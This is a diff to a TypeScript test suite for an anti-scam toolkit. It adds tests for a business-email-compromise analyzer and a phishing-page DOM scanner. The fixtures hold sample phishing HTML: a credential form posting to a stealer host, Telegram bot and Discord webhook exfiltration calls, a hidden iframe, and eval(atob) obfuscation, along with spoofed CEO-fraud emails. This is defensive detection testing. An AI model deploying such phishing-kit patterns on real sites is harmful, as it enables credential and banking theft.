@@ -14,6 +14,8 @@ import {
   listScamGraphCampaigns,
 } from "./scam-knowledge-graph.js";
 import { analyzeCryptoScam } from "./crypto-scam-inspector.js";
+import { analyzeBecEmail } from "./bec-email-forensics.js";
+import { analyzeHtmlPhishingDom } from "./html-phishing-dom-analyzer.js";
 import { TrustGuardSDK } from "../../sdk/trustguard-sdk.js";
 
 /**
@@ -285,7 +287,7 @@ async function runHeavyTestSuite(): Promise<void> {
     };
 
     assert.equal(manifest.manifest_version, 3, "Must be Manifest V3");
-    assert.equal(manifest.version, "2.0.0", "Must be upgraded to v2.0.0");
+    assert.equal(manifest.version, "2.1.0", "Must be upgraded to v2.1.0");
     assert.ok(manifest.permissions.includes("contextMenus"), "Must request contextMenus");
     assert.ok(manifest.host_permissions.includes("http://localhost:4002/*"), "Must allow :4002");
     assert.ok(manifest.host_permissions.includes("http://localhost:4001/*"), "Must allow :4001");
@@ -296,8 +298,12 @@ async function runHeavyTestSuite(): Promise<void> {
 
     const contentJs = readFileSync(resolve(extDir, "content.js"), "utf8");
     assert.ok(contentJs.includes("chatgpt.com") && contentJs.includes("claude.ai") && contentJs.includes("gemini.google.com"), "Must protect ChatGPT/Claude/Gemini paste");
+    assert.ok(contentJs.includes("ANALYZE_HTML_DOM"), "Must send DOM snapshots to /analyze-html-dom");
 
-    return `MV3 v${manifest.version} valid (${manifest.name}), ${requiredFiles.length}/8 files + AI Paste Guard verified`;
+    const demoPhishHtml = readFileSync(resolve(extDir, "test-phishing-page.html"), "utf8");
+    assert.ok(demoPhishHtml.includes("api.telegram.org/botDEMO/sendMessage"), "Demo phishing page must include Telegram exfil test signature");
+
+    return `MV3 v${manifest.version} valid (${manifest.name}), ${requiredFiles.length}/8 files + AI Paste Guard + DOM Kit Scanner verified`;
   });
 
   // TEST 7: Crypto / Pig-Butchering / Web3 Wallet Drainer (approve MAX_UINT256, Seed Phrase, Thuế 20%)
@@ -416,6 +422,193 @@ async function runHeavyTestSuite(): Promise<void> {
       assert.equal(liveSdk.verifyDecisionToken(liveGuard.decisionToken), true);
 
       return `/sdk/demo-bank=200, /sdk/trustguard.js=200, /analyze-crypto-scam=BLOCK(${cryptoJson.data.riskScore}), liveSDK=BLOCK(coolingOff=${liveGuard.coolingOffSec}s)`;
+    } finally {
+      child.kill("SIGKILL");
+      if (process.platform === "win32" && child.pid) {
+        spawn("taskkill", ["/pid", String(child.pid), "/T", "/F"], { stdio: "ignore" });
+      }
+    }
+  });
+
+  // TEST 10: BEC Email — CEO Fraud + Reply-To Hijack + SPF/DKIM/DMARC Fail + Double-Extension .pdf.exe
+  await check("10. BEC Email Forensics (CEO Fraud + Reply-To Hijack + SPF/DKIM Fail + .pdf.exe)", () => {
+    const res = analyzeBecEmail({
+      from: "Tổng Giám Đốc <ceo@congty-abc.com.vn>",
+      replyTo: "ceo.urgent.2026@gmail.com",
+      returnPath: "bounce@mailer-unknown.xyz",
+      authenticationResults: "mx.vn; spf=fail; dkim=fail; dmarc=fail",
+      subject: "KHẨN: Thanh toán hợp đồng trước 16h",
+      body: "Giám đốc đang họp, em chuyển gấp tiền hợp đồng sang số tài khoản mới trước 16h nhé, giữ bí mật!",
+      attachments: ["HopDong_ThanhToan_2026.pdf.exe"],
+    });
+    assert.equal(res.verdict, "BLOCK");
+    assert.equal(res.riskScore, 100);
+    assert.equal(res.replyToHijacked, true);
+    assert.deepEqual(res.authHeaderStatus, { spf: "FAIL", dkim: "FAIL", dmarc: "FAIL" });
+    assert.ok(res.dangerousAttachments.includes("HopDong_ThanhToan_2026.pdf.exe"));
+    return `verdict=${res.verdict}, score=${res.riskScore}, cat=${res.becCategory}, hijack=${res.replyToHijacked}, flags=${res.redFlags.length}`;
+  });
+
+  // TEST 11: BEC Email — Lookalike Partner Domain (Levenshtein 1 char) + Vendor Bank Change + .xlsm
+  await check("11. BEC Email Forensics (Lookalike Partner Domain + Vendor Bank Change + .xlsm)", () => {
+    const res = analyzeBecEmail({
+      from: "accounting@vietc0mbank.com.vn",
+      authenticationResults: "spf=softfail; dkim=none; dmarc=none",
+      subject: "Thông báo đổi số tài khoản thụ hưởng mới",
+      body: "Tài khoản cũ đang kiểm toán, quý công ty vui lòng chuyển sang STK mới theo file đính kèm.",
+      attachments: ["BangKe_HoaDon_2026.xlsm", "Invoice_View.html"],
+    });
+    assert.equal(res.verdict, "BLOCK");
+    assert.ok(res.riskScore >= 90);
+    assert.equal(res.spoofedTargetDomain, "vietcombank.com.vn");
+    assert.equal(res.dangerousAttachments.length, 2);
+    return `verdict=${res.verdict}, score=${res.riskScore}, spoofed=${res.spoofedTargetDomain}, badFiles=${res.dangerousAttachments.length}`;
+  });
+
+  // TEST 12: BEC Email — Legitimate Corporate Email (SPF/DKIM/DMARC Pass -> ALLOW)
+  await check("12. BEC Email Forensics (Clean Corporate Email -> ALLOW)", () => {
+    const res = analyzeBecEmail({
+      from: "ketoan@vietcombank.com.vn",
+      replyTo: "ketoan@vietcombank.com.vn",
+      returnPath: "ketoan@vietcombank.com.vn",
+      authenticationResults: "mx.vn; spf=pass; dkim=pass; dmarc=pass",
+      subject: "Lịch họp định kỳ tháng 12",
+      body: "Kính gửi anh/chị lịch họp tổng kết quý 4 vào sáng thứ Hai tuần sau.",
+      attachments: ["LichHop_Q4.pdf"],
+    });
+    assert.equal(res.verdict, "ALLOW");
+    assert.equal(res.riskScore, 0);
+    assert.equal(res.replyToHijacked, false);
+    assert.equal(res.dangerousAttachments.length, 0);
+    return `verdict=${res.verdict}, score=${res.riskScore}, spf=${res.authHeaderStatus.spf}`;
+  });
+
+  // TEST 13: HTML/DOM Phishing Kit — Telegram Bot Exfil + Brand Title Mismatch + External Form + Obfuscated JS
+  await check("13. HTML/DOM Phishing Kit (Telegram Bot Exfil + Vietcombank Title + eval(atob))", () => {
+    const fakeHtml = `
+      <html><head><title>Vietcombank Digibank - Xác minh bảo mật</title></head>
+      <body>
+        <form action="https://stealer-host.xyz/collect" method="POST">
+          <input type="text" name="username" />
+          <input type="password" name="password" />
+          <input name="otp" placeholder="Nhập mã OTP" />
+        </form>
+        <script>
+          const u = "https://api.telegram.org/bot77889900:AAFakeDemoSecretToken/sendMessage";
+          eval(atob("Y29uc29sZS5sb2coMSk="));
+        </script>
+      </body></html>
+    `;
+    const res = analyzeHtmlPhishingDom({
+      url: "https://vietcombank.login-verify.top/auth",
+      htmlSnapshot: fakeHtml,
+    });
+    assert.equal(res.verdict, "BLOCK");
+    assert.ok(res.riskScore >= 96);
+    assert.equal(res.kitType, "TELEGRAM_EXFIL_PHISHING_KIT");
+    assert.equal(res.impersonatedBrand, "Vietcombank");
+    assert.equal(res.indicators.telegramExfilDetected, true);
+    assert.equal(res.indicators.credentialFormDetected, true);
+    assert.equal(res.indicators.obfuscatedJsDetected, true);
+    assert.ok(res.exfilEndpoints[0].includes("REDACTED_BOT_TOKEN"), "Bot token must be redacted");
+    return `verdict=${res.verdict}, score=${res.riskScore}, kit=${res.kitType}, brand=${res.impersonatedBrand}`;
+  });
+
+  // TEST 14: HTML/DOM Phishing Kit — Discord Webhook + Hidden iframe + Fake Account-Lock Countdown
+  await check("14. HTML/DOM Phishing Kit (Discord Webhook + Hidden iframe + Fake Countdown)", () => {
+    const fakeHtml = `
+      <html><head><title>VNeID Định Danh Mức 2</title></head>
+      <body>
+        <iframe src="https://evil.top/clickjack" style="opacity:0;width:0;height:0"></iframe>
+        <script>
+          fetch("https://discord.com/api/webhooks/1234567890/SecretWebhookDemoToken", { method: "POST" });
+          setInterval(() => { document.title = "Tài khoản sẽ tự động khóa sau 00:59"; }, 1000);
+        </script>
+      </body></html>
+    `;
+    const res = analyzeHtmlPhishingDom({
+      url: "https://vneid-verify.xyz/cap-do-2",
+      htmlSnapshot: fakeHtml,
+    });
+    assert.equal(res.verdict, "BLOCK");
+    assert.ok(res.riskScore >= 92);
+    assert.equal(res.indicators.discordWebhookDetected, true);
+    assert.equal(res.indicators.hiddenIframeDetected, true);
+    assert.equal(res.indicators.fakeCountdownDetected, true);
+    return `verdict=${res.verdict}, score=${res.riskScore}, kit=${res.kitType}, flags=${res.redFlags.length}`;
+  });
+
+  // TEST 15: Live HTTP Smoke Test Phase 6 Routes (/analyze-email, /analyze-html-dom, 3-Scenario /sdk/demo-bank)
+  await check("15. Live HTTP Smoke Test Phase 6 (/analyze-email, /analyze-html-dom, 3-Scenario SDK)", async () => {
+    const testPort = 4094;
+    const here = dirname(fileURLToPath(import.meta.url));
+    const entryPath = resolve(here, "../index.ts");
+    const child = spawn(
+      process.platform === "win32" ? "cmd.exe" : "npx",
+      process.platform === "win32" ? ["/c", "npx", "tsx", entryPath] : ["tsx", entryPath],
+      { env: { ...process.env, ANTI_SCAM_PORT: String(testPort) }, stdio: "ignore" },
+    );
+
+    try {
+      let ready = false;
+      for (let i = 0; i < 25; i++) {
+        try {
+          const h = await fetch(`http://localhost:${testPort}/health`);
+          if (h.ok) {
+            ready = true;
+            break;
+          }
+        } catch {
+          // retry
+        }
+        await new Promise((r) => setTimeout(r, 200));
+      }
+      assert.ok(ready, "Anti-Scam server did not start for Phase 6 smoke test");
+
+      const emailRes = await fetch(`http://localhost:${testPort}/api/v1/scam/analyze-email`, {
+        method: "POST",
+        headers: { "content-type": "application/json" },
+        body: JSON.stringify({
+          from: "CEO <ceo@partner-vn.com>",
+          replyTo: "attacker@gmail.com",
+          authenticationResults: "spf=fail; dkim=fail; dmarc=fail",
+          body: "Giám đốc đang họp, chuyển gấp tiền hợp đồng sang STK mới trước 16h!",
+          attachments: ["Invoice.pdf.exe"],
+        }),
+      });
+      assert.equal(emailRes.status, 200);
+      const emailJson = (await emailRes.json()) as { success: boolean; data: { verdict: string; riskScore: number } };
+      assert.equal(emailJson.success, true);
+      assert.equal(emailJson.data.verdict, "BLOCK");
+
+      const demoPhishHtml = readFileSync(resolve(here, "../../chrome-extension/test-phishing-page.html"), "utf8");
+      const domRes = await fetch(`http://localhost:${testPort}/api/v1/scam/analyze-html-dom`, {
+        method: "POST",
+        headers: { "content-type": "application/json" },
+        body: JSON.stringify({
+          url: "https://vietcombank.login-verify.top/xacminh-otp",
+          htmlSnapshot: demoPhishHtml,
+        }),
+      });
+      assert.equal(domRes.status, 200);
+      const domJson = (await domRes.json()) as {
+        success: boolean;
+        data: { verdict: string; kitType: string; indicators: { telegramExfilDetected: boolean } };
+      };
+      assert.equal(domJson.success, true);
+      assert.equal(domJson.data.verdict, "BLOCK");
+      assert.equal(domJson.data.indicators.telegramExfilDetected, true);
+
+      const bankDemoHtml = await (await fetch(`http://localhost:${testPort}/sdk/demo-bank`)).text();
+      assert.ok(
+        bankDemoHtml.includes("data-scenario=\"police\"") &&
+          bankDemoHtml.includes("data-scenario=\"quishing\"") &&
+          bankDemoHtml.includes("data-scenario=\"crypto25m\"") &&
+          bankDemoHtml.includes("verify-table"),
+        "Bank SDK demo must have all 3 scenarios & SHA-256 verification table",
+      );
+
+      return `/analyze-email=BLOCK(${emailJson.data.riskScore}), /analyze-html-dom=${domJson.data.kitType}, /sdk/demo-bank=3-scenarios+SHA256-table`;
     } finally {
       child.kill("SIGKILL");
       if (process.platform === "win32" && child.pid) {
